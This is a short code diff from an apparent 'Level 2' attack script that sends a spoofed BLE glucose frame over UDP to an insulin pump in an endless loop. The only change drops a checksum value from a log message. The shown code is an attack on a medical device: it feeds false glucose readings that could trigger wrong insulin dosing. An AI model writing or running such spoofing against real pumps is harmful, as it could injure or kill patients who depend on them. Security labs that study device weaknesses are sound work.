@@ -25,7 +25,7 @@ print(f"[Level 2] Full frame ({len(ble_frame)} bytes): {ble_frame.hex()}")
 try:
     while True:
         sock.sendto(ble_frame, (PUMP_IP, PUMP_PORT))
-        print(f"[Level 2] Sent spoofed glucose: {data_payload[0]} mg/dL (checksum=0x{checksum:02X})")
+        print(f"[Level 2] Sent spoofed glucose: {data_payload[0]} mg/dL")
         time.sleep(5)
 except KeyboardInterrupt:
     print("\n[Level 2] Attack stopped")
